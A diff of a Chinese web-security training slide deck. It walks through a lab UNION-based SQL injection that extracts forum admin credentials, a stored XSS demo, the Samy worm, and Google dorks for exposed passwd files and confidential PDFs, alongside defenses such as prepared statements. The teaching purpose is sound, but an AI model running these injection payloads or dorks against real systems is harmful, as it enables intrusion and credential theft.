+用户资料 Admin；我的联系方式：邮件地址 yourmail@server.com；最新发表的帖子：No Matches Found...；用户名：Admin；总发贴数：1；个人主页：没有个人主页；返回上一页。
+
+
 - SQL Injection：Case
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=1
 
@@ -967,7 +1225,17 @@ http://www.w3school.com.cn/sql/sql_union.asp
 从报错来看，程序员把’替换成了’’
 
 - SQL Injection：Step 1
-![image](assets/software-testing-035/image-108.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2'`。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]第 1 行：'' 附近有语法错误。
+/bbs/pop_profile.asp，行84
+
+
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2’
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2’
@@ -982,7 +1250,18 @@ id估计是数字，所以，加一个字符，进行试错
 
 但是依然有SQL报错，很可能是后台有两条SQL语句都分别用到了id变量，而两语句使用的环境不同。
 
-![image](assets/software-testing-035/image-109.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2--`；用户栏 test。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]第 1 行：'2' 附近有语法错误。
+/bbs/pop_profile.asp，行207
+邮件地址：teset@te.com
+
+
 - SQL Injection：Step 2
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2--
 
@@ -1003,7 +1282,17 @@ id估计是数字，所以，加一个字符，进行试错
 从错误行号来看，第一句SQL位于84行，第二句SQL位于207行。
 
 - SQL Injection：Step 3
-![image](assets/software-testing-035/image-110.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2)--`。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]第 1 行：')' 附近有语法错误。
+/bbs/pop_profile.asp，行84
+
+
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2)--
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2)--
@@ -1017,7 +1306,18 @@ Union要求前后两句对应的数据项数量相同，类型一致，因此需
 方法是用order by n，逐步增加n。
 
 - SQL Injection：Step 4
-![image](assets/software-testing-035/image-111.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2%20order%20by%2030--`；用户栏 test。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'order' 附近有语法错误。
+/bbs/pop_profile.asp，行207
+邮件地址：teset@te.com
+
+
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 order by 30—
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 order by 30—
@@ -1029,7 +1329,17 @@ Union要求前后两句对应的数据项数量相同，类型一致，因此需
 ## N=30正常，N=31错误！因此第一句SQL有30项。
 
 - SQL Injection：Step 5
-![image](assets/software-testing-035/image-112.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2%20order%20by%2031--`。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]ORDER BY 子句中的位置号 31 超过了选择列表中项数目。
+/bbs/pop_profile.asp，行84
+
+
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 order by 31--
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 order by 31--
@@ -1038,7 +1348,17 @@ Union要求前后两句对应的数据项数量相同，类型一致，因此需
 
 ## 由于union还要求类型一致，30项要逐个猜测类型是不现实的，因此用通配符null! 准备30个null。提示这个错误的原因说明前一句sql中有image类型，而union缺省是distinct的，要解决这个问题，使用union all即可。
 
-![image](assets/software-testing-035/image-113.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏可见开头：`http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2%20union%20select%20null,null,null,null,nu`（右端截断）。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]不能以 DISTINCT 方式选择 text、ntext 或 image 数据类型。
+/bbs/pop_profile.asp，行84
+
+
 - SQL Injection：Step 6
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 union select null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null—
 
@@ -1052,7 +1372,18 @@ Union 只需要类型一致,如果传入的是null的话,实际上没有进行�
 ## 使用Union All后，
 终于又看到了test的信息。
 
-![image](assets/software-testing-035/image-114.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏开头：`http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2%20union%20all%20select%20null,null,null,`（右端截断）。用户资料 test。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：teset@te.com
+
+
 - SQL Injection：Step 7
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=2 union all select null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null—
 
@@ -1066,7 +1397,18 @@ Union 只需要类型一致,如果传入的是null的话,实际上没有进行�
 即使为null
 
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null—
-![image](assets/software-testing-035/image-115.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏开头：`http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9%20union%20all%20select%`（右端截断）。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+/bbs/pop_profile.asp，行207
+邮件地址：No address specified...
+
+
 - SQL Injection：Step 8
 - 这两个位置显示的是30项null中的某两个。因此可以利用这里来回显信息！
 
@@ -1076,7 +1418,17 @@ Union 只需要类型一致,如果传入的是null的话,实际上没有进行�
 
 ## 需要找到这两个数据位于30个null中的何处。首先试验把第二个null换成字符型的’null’。错误提示有语法错误。
 
-![image](assets/software-testing-035/image-116.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏开头：`http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9%20union%20all%20select%20null,'null',null,null,`（右端截断）。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'null' 附近有语法错误。
+/bbs/pop_profile.asp，行84
+
+
 - SQL Injection：Step 9
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,'null',null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null—
 
@@ -1089,7 +1441,18 @@ Select可以加入
 ## 如果对SQL语法熟悉的话，
 就知道有一个char函数可供利用
 
-![image](assets/software-testing-035/image-117.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏开头：`http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9%20union%20all%20select%20null,char(64),null,n`（右端截断）。用户资料显示 @。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：No address specified...
+
+
 - SQL Injection：Step 10
 - 64是@的ASCII码数值，10进制。@成功回显
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,char(64),null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null--
@@ -1106,7 +1469,18 @@ SELECT CHAR(67,72,65,82);
 ## SQL Injection：Step 11
 
 - 试出两个回显点的位置：
-![image](assets/software-testing-035/image-118.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏可见片段：`y&id=9%20union%20all%20select%20null,char(64),null,char(65),null,`（首尾截断）。用户栏 @。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union'（后续右端截断）。
+/bbs/pop_profile.asp，行207
+邮件地址：A
+
+
 - 第二个null位置回显于此处
 - 第四个null位置回显于此处
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,char(64),null,char(65),null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null--
@@ -1117,7 +1491,17 @@ SELECT CHAR(67,72,65,82);
 
 ## SQL Injection：Step 12
 
-![image](assets/software-testing-035/image-119.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；地址栏可见片段 `on%20all%20select%20null,password,null,null,null,null,null,null,null,null,null,`（首尾截断）。
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+缺少 'End'
+/iisHelp/common/500-100.asp，行242
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e37'
+[Microsoft][ODBC SQL Server Driver][SQL Server]对象名 'users' 无效。
+/bbs/pop_profile.asp，行84
+
+
 - 把后面的sql替换成select null,password,null,...,null from users的形式，
 - 希望能显示一个密码，但是失败了。
 - 系统不存在users表。
@@ -1177,7 +1561,26 @@ SELECT CHAR(67,72,65,82);
 - 首先简单测试一下：
 - Select name from syscolumns where name like ‘%p%’
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,name,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null from syscolumns where name like char(0x25)%2Bchar(0x70)%2Bchar(0x25)--
-![image](assets/software-testing-035/image-120.jpg)
+
+
+Internet Explorer；用户资料：parent_obj
+
+地址栏可见截断部分：`...null%20from%20syscolumns%20where%20name%20like%20char(0x25)%2Bchar(0x70)%2Bchar(0x25)--`
+
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+
+缺少 'End'
+
+/iisHelp/common/500-100.asp，行242
+
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：No address specified...
+
+
 - 有一列为parent_obj符合条件
 
 > 备注：%是模糊查询,中间有p的字段
@@ -1186,7 +1589,26 @@ SELECT CHAR(67,72,65,82);
 
 ## SQL Injection：Step 15
 
-![image](assets/software-testing-035/image-121.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer
+地址栏显示内部教学论坛的 pop_profile.asp，mode=display，id参数中含截断的 UNION ALL SELECT 查询。
+用户资料：FORUM_FORUM
+
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+
+缺少 'End'
+
+/iisHelp/common/500-100.asp，行242
+
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：F_PASSWORD_NEW
+
+
 - 下面的查询列出所有含有类似pass列的表名和列名：
 - Select sysobjects.name, syscolumns.name from syscolumns, sysobjects where syscolumns.name like ‘%pass%’ and sysobject.type=‘U’ and sysobject.id=syscolumns.id
 - 系统中有一个FORUM_FORUM表，含有一列F_PASSWORD_NEW
@@ -1198,7 +1620,26 @@ SELECT CHAR(67,72,65,82);
 ## SQL Injection：Step 16
 
 - 但是我们对Forum_Forum这个表不感兴趣，所以查一下结果数目。使用count(*)查询结果为2；
-![image](assets/software-testing-035/image-122.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer
+地址栏显示同一内部论坛查询，包含截断的 count(*) 表达式。
+用户资料：2
+
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+
+缺少 'End'
+
+/iisHelp/common/500-100.asp，行242
+
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：2
+
+
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,count(*),null,count(*),null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null from syscolumns,sysobjects where syscolumns.name like char(0x25)%2Bchar(0x70)%2Bchar(0x61)%2Bchar(0x73)%2Bchar(0x73)%2Bchar(0x25) and sysobjects.type=char(0x55) and sysobjects.id=syscolumns.id--
 
@@ -1207,7 +1648,26 @@ SELECT CHAR(67,72,65,82);
 ## SQL Injection：Step 17
 
 - 因此对后一句使用order by 2 desc（可以反复多试一下不同的排序方式）直到最后显示出表名FORUM_MEMBERS中含有M_PASSWORD列；
-![image](assets/software-testing-035/image-123.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer
+地址栏可见截断的 char() 编码及 sysobjects.type 条件。
+用户资料：FORUM_MEMBERS
+
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+
+缺少 'End'
+
+/iisHelp/common/500-100.asp，行242
+
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：M_PASSWORD
+
+
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,sysobjects.name,null,syscolumns.name,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null from syscolumns,sysobjects where syscolumns.name like char(0x25)%2Bchar(0x70)%2Bchar(0x61)%2Bchar(0x73)%2Bchar(0x73)%2Bchar(0x25) and sysobjects.type=char(0x55) and sysobjects.id=syscolumns.id order by 2 desc--
 
@@ -1217,7 +1677,26 @@ SELECT CHAR(67,72,65,82);
 
 - 猜测还有M_NAME一列。
 - 最后查询出系统含有admin用户，其口令为admin。
-![image](assets/software-testing-035/image-124.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer
+地址栏显示同一内部教学论坛的 pop_profile.asp 查询。
+用户资料：Admin
+
+Microsoft VBScript 编译器错误 错误 '800a03f6'
+
+缺少 'End'
+
+/iisHelp/common/500-100.asp，行242
+
+Microsoft OLE DB Provider for ODBC Drivers 错误 '80040e14'
+
+[Microsoft][ODBC SQL Server Driver][SQL Server]在关键字 'union' 附近有语法错误。
+
+/bbs/pop_profile.asp，行207
+我的联系方式；邮件地址：admin
+
+
 - http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,m_name,null,m_password,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null from forum_members--
 
 > 备注：http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=9 union all select null,m_name,null,m_password,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null,null from forum_members--
@@ -1271,9 +1750,9 @@ and exists (select * from admin where id=1 and mid(password,1,1))<=’m’ ,返�
 - 安全需求工程
 - 设计安全
 - 发布
-![image](assets/software-testing-035/image-125.png)
-![image](assets/software-testing-035/image-126.png)
-![image](assets/software-testing-035/image-127.png)
+
+
+
 - 安全编码
 - 补丁管理
 - 配置加固
@@ -1297,8 +1776,24 @@ and exists (select * from admin where id=1 and mid(password,1,1))<=’m’ ,返�
 - 验证所有的输入点，包括Get，Post，Cookie以及其他HTTP头；
 - 2.使用符合规范的数据库访问语句
 - 正确使用静态查询语句，如PreparedStatement
-![image](assets/software-testing-035/image-128.png)
-![image](assets/software-testing-035/image-129.jpg)
+
+
+Microsoft · patterns & practices
+Improving Web Application Security
+Threats and Countermeasures
+小字号 Foreword 署名无法清晰辨认。
+
+
+
+
+Microsoft
+WRITING SECURE CODE
+2 Second Edition
+Michael Howard and David LeBlanc
+Practical strategies and techniques for secure application coding in a networked world
+“Required reading at Microsoft.” — Bill Gates
+
+
 
 <!-- slide: 87 -->
 
@@ -1392,8 +1887,8 @@ Csrf：伪造请求
 
 ## 存储式XSS-攻击简介（Stored XSS）
 
-![image](assets/software-testing-035/image-130.jpg)
-![image](assets/software-testing-035/image-131.png)
+
+
 - 1. 正常服务器信息
 - 2. 服务器存储恶意代码
 - 3. 用户浏览网页
@@ -1421,7 +1916,7 @@ Csrf：伪造请求
 - 3
 - 4
 - 5
-![image](assets/software-testing-035/image-132.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 
 <!-- slide: 94 -->
 
@@ -1431,14 +1926,37 @@ Csrf：伪造请求
 - <script>alert(‘hello’)</script>
 - 学员练习
 - 3Min
-![image](assets/software-testing-035/image-133.jpg)
+
+
+屏幕大小：800×600
+格式：工具栏（B、斜体、U等）；字体；3；黑色
+主题：aaa
+内容：
+```html
+<script>alert('hello')</script>
+```
+* HTML代码关闭
+* 论坛代码开启
+模式：基本
+显示个人签名（选中）
+[发表新帖子] [预览] [全部清除]
+
+
 
 <!-- slide: 95 -->
 
 ## 存储式XSS攻击实验
 
 - Step 2.以admin用户登录论坛浏览刚才那个新帖子。
-![image](assets/software-testing-035/image-134.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer
+页面：SIEMENS；主页 | 个人资料 | 会员注册 | 最新帖子 | 发贴排行 | 搜索 | 帮助
+欢迎你，admin　登出
+管理选项
+Microsoft Internet Explorer 弹窗：hello；[OK]。
+
+
 - 恶意代码
 - 执行！
 
@@ -1466,11 +1984,11 @@ Csrf：伪造请求
 - 普通合法会话
 - 安全上下文:
 - 目标站点
-![image](assets/software-testing-035/image-135.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 - 攻击者
 - Web服务器
 - 普通用户客户端
-![image](assets/software-testing-035/image-136.png)
+
 - 1
 - 2
 - 3
@@ -1511,7 +2029,11 @@ XSS漏洞可利用的标志就是“Hello!”，一旦示意代码可以在用�
 - 首先，代码发起XMLHTTP请求，Get到此用户的修改个人信息页面，获取必要的信息；
 - 代码保留这些必要的信息，同时用代码本身覆盖此用户的个人介绍，最后利用XMLHTTP完成修改；
 - 此用户的个人介绍中被嵌入了该段代码。进而可以传染给其他人。
-![image](assets/software-testing-035/image-137.jpg)
+
+
+MySpace 旧版 Mail Center / Friend Request Manager 页面。可见 I graduated in: State / Year / GO；好友申请列表各条目有 Approve、Deny、Send Message 按钮。红箭头指向页面顶部遮挡的地址与内容、好友申请计数、列表及头像。可辨红色标注：BACK URL、LINK、SHE WANTS ME。部分其他红字不可靠，未补写。姓名和头像不复制。
+
+
 - 作者本人提供了详细的技术细节讲解，见http://namb.la/popular/tech.html
 
 <!-- slide: 100 -->
@@ -1543,7 +2065,45 @@ XSS漏洞可利用的标志就是“Hello!”，一旦示意代码可以在用�
 ## 2007-9-27：新发现的XSS站点
 
 - Bubble
-![image](assets/software-testing-035/image-138.jpg)
+
+
+XSS Archive | Famous and Government Websites | XSSed.com - Microsoft Internet Explorer
+Columns: Date, Author, Domain, R, S, F, PR, Category, Mirror.
+所有可见日期均为27/09/07。历史档案列表（非当前漏洞验证）：
+
+| Author | Domain | PR | Category |
+|---|---|---:|---|
+| st@rext | www.ferizli.gov.tr | 6767797 | Redirect |
+| st@rext | gulagac.meb.gov.tr | 2126 | Redirect |
+| st@rext | www.antalyasm.gov.tr | 656638 | Redirect |
+| st@rext | gumushanegsim.gov.tr | 7484622 | Redirect |
+| st@rext | develi.meb.gov.tr | 2126 | Redirect |
+| kusomiso.com | webftp.dreamhost.com | 3384 | XSS |
+| st@rext | www.zoneedit.com | 21897 | XSS |
+| st@rext | www.zoneedit.com | 21897 | XSS |
+| st@rext | republican.assembly.ca.gov | 1330 | XSS |
+| Narcoticxs | www.toshiba.com | 4394 | Redirect |
+| Narcoticxs | www.fmis.army.mil | 5402 | XSS |
+| st@rext | askgeorge.wa.gov | 6802 | XSS |
+| st@rext | www.courts.wa.gov | 6802 | XSS |
+| kusomiso.com | www.excite.co.jp | 618 | Redirect |
+| BackDoor | www.eastdevon.gov.uk | 625923 | XSS |
+| Narcoticxs | search.nlm.nih.gov | 404 | XSS |
+| Narcoticxs | www.nytimes.com | 214 | XSS |
+| Narcoticxs | jobsearch.studentjobs.gov | 262060 | XSS |
+| Narcoticxs | jobsearch.studentjobs.gov | 262060 | XSS |
+| Narcoticxs | my.studentjobs.gov | 262060 | XSS |
+| kusomiso.com | www.exblog.jp | 701 | XSS |
+| www.r3t.n3t.nl | jondaryan.qld.gov.au | 8767 | XSS |
+| UberOn | forums.cnet.com | 169 | XSS |
+| kusomiso.com | support.apple.com | 84 | XSS |
+| UberOn | usgovinfo.about.com | 115 | XSS |
+| UberOn | environment.about.com | 115 | XSS |
+| UberOn | graphicsoft.about.com | 115 | XSS |
+
+各项 S 为星号、F 为红叉、Mirror 显示 mirror；部分 R 列有 R 标记。
+
+
 
 <!-- slide: 102 -->
 
@@ -1556,9 +2116,9 @@ XSS漏洞可利用的标志就是“Hello!”，一旦示意代码可以在用�
 - 安全需求工程
 - 设计安全
 - 发布
-![image](assets/software-testing-035/image-139.png)
-![image](assets/software-testing-035/image-140.png)
-![image](assets/software-testing-035/image-141.png)
+
+
+
 - 安全编码
 - 补丁管理
 - 配置加固
@@ -1581,9 +2141,9 @@ XSS漏洞可利用的标志就是“Hello!”，一旦示意代码可以在用�
 - 但是由于HTML的复杂性以及浏览器的松散解释特性，攻击者常常可以找到绕过过滤的方法。
 - Bubble
 - 在设计开发阶段就考虑XSS问题，是最有效的防范办法；
-![image](assets/software-testing-035/image-142.png)
-![image](assets/software-testing-035/image-143.png)
-![image](assets/software-testing-035/image-144.jpg)
+
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
+
 - 输出是XSS最终生效的地方，因此在此处理是最全面的。
 - 但输出往往需要开发者逐个处理，因此非常繁琐，一旦开发者疏忽，就容易造成漏洞。
 - 输入编码
@@ -1638,7 +2198,33 @@ XSS漏洞可利用的标志就是“Hello!”，一旦示意代码可以在用�
 ## 永远不要开启自动登录！！
 
 - 您可以从http://www.gnucitizen.org/blog/google-gmail-e-mail-hijack-technique/看到一次攻击（只要您曾经开启了gmail的自动登录功能,该攻击就会导致您的私人信件被自动转发到攻击者的信箱，持续到2007年9月有效）
-![image](assets/software-testing-035/image-145.jpg)
+
+
+Welcome to Gmail - Microsoft Internet Explorer
+
+Gmail by Google BETA
+Welcome to Gmail
+A Google approach to email.
+
+Gmail is a new kind of webmail, built on the idea that email can be more intuitive, efficient, and useful. And maybe even fun. After all, Gmail has:
+
+**Fast search**
+Use Google search to find the exact message you want, no matter when it was sent or received.
+
+**Lots of space**
+Over 2906.342745 megabytes (and counting) of free storage so you'll never need to delete another message.
+
+**Chat right inside Gmail**
+It's just one click to chat with the people you already email. You can even save your chats in your Gmail account. Learn more
+
+Sign in to Gmail with your Google Account
+Username: [blank]
+Password: [blank]
+Remember me on this computer.
+Sign in
+I cannot access my account
+
+
 - 永远不要选中这个！
 
 <!-- slide: 107 -->
@@ -1667,8 +2253,27 @@ Google Hack：已知漏洞，寻找目标站点
 
 - Google: 黑客的朋友
 - Google Hack
-![image](assets/software-testing-035/image-146.jpg)
-![image](assets/software-testing-035/image-147.jpg)
+
+
+Google s3a|2ch - Microsoft Internet Explorer
+Google 搜索页的 Hacker / leetspeak 语言风格；地址栏显示 `http://www.google.com/custom?hl=xx-hacker`。搜索按钮 z34r<|-|；底部 900913 |-|0|V|3 - 4|| 480u7 Google；©2007 Google。
+
+
+
+
+SYNGRESS
+Google Hacking FOR PENETRATION TESTERS
+Johnny Long
+Foreword by Ed Skoudis
+
+Explore the Dark Side of Googling
+- Morph Google from "Directory Assistance Please" into a Rig Mounted Pneumatic Rock Drill
+- See How Bad Guys Use Perlscans, CGI Scans, and Web Server Fingerprinting to Stroll in the Back Door of Your Enterprise
+- Slam the Door on Malicious Google Hacks That Expose Your Organization's Information Caches, Firewalls, IDS Logs, and Password Databases
+
+封面引语：Understanding the adversary mindset is an important element in designing and developing effective protective strategies. — Amit Yoran, Former Director of the National Cyber Security Division, Department of Homeland Security.
+
+
 - 前面的PPT中
 - 已经两次用到了
 - Google Hack
@@ -1705,25 +2310,51 @@ Google Hack：已知漏洞，寻找目标站点
 
 ## intitle: “Index of..etc” passwd
 
-![image](assets/software-testing-035/image-148.jpg)
+历史教学截图：Google搜索结果显示多个公开目录 Index of /etc/ 与 passwd 文件；第二个 Internet Explorer 窗口显示某服务器的 /etc/ 目录，条目有 miva.conf、miva.conf-dist、miva.conf-dist.BSDi、miva.conf.BSDi、passwd、passwd.old、protocols、pwd.db、relayers 及 resolv.conf（末尾部分遮挡）。前景窗打开历史 passwd 文件，显示冒号分隔的账户、密码散列、UID、GID、账户说明、主目录及登录/邮件字段。可见真实密码散列与个人账户资料，出于保护隐私不将这些凭据复制到检索库。
 
 <!-- slide: 112 -->
 
 ## “Microsoft-IIS/5.0 server at” -google
 
-![image](assets/software-testing-035/image-149.jpg)
+
+
+Google 中文历史查询结果约449项（0.22秒），显示 Microsoft-IIS/5.0 Server at 的索引页示例。前景 Internet Explorer 窗口标题 Index of /crystal17，当时的目录条目：
+|名称|修改时间|大小|
+|---|---|---|
+| dinner24/ |25-Apr-2004 18:12|-|
+| domino/ |25-Apr-2004 17:51|-|
+| open22/ |23-Apr-2004 20:04|-|
+| racing.html |23-Apr-2004 21:28|2.9K|
+| sm_brain.jpg |23-Apr-2004 19:34|2.6K|
+页脚 Microsoft-IIS/5.0 Server ... Port 80。
+背景还可见 Index of /Daemon、Index of /utilidades。
+
+
 
 <!-- slide: 113 -->
 
 ## confidential nokia siemens filetype:pdf
 
-![image](assets/software-testing-035/image-150.jpg)
+历史 Google 搜索结果展示公开索引到标为 Confidential 的 PDF，约33,500项。可见结果：Nokia Siemens Networks Confidential、Q2 result slides、Q2 result slides in Finnish tuloskalvot。前景 Adobe Acrobat 打开 FMC_executive_presentation_final.pdf，第5/12页，标题 Embrace convergence；中间环状图文字 Presence、Messaging、Conferencing、Group management、Mobile TV、Mobile gaming、File sharing、Mobile music。页脚 FNO = Fixed Network Operator; MNO = Mobile Network ...（裁断）、Confidential、© Nokia Siemens Networks。
 
 <!-- slide: 114 -->
 
 ## intitle:”Index.of” intext:asp
 
-![image](assets/software-testing-035/image-151.jpg)
+
+
+历史 Google 搜索结果显示 ASP 目录索引，约138,000项（0.31秒）。结果标题 Index of - ASP ListPics、Index of /books/ASP、Index of /.../luntan/_vti_cnf。前景目录窗口列出：
+|名称|日期|大小|
+|---|---|---|
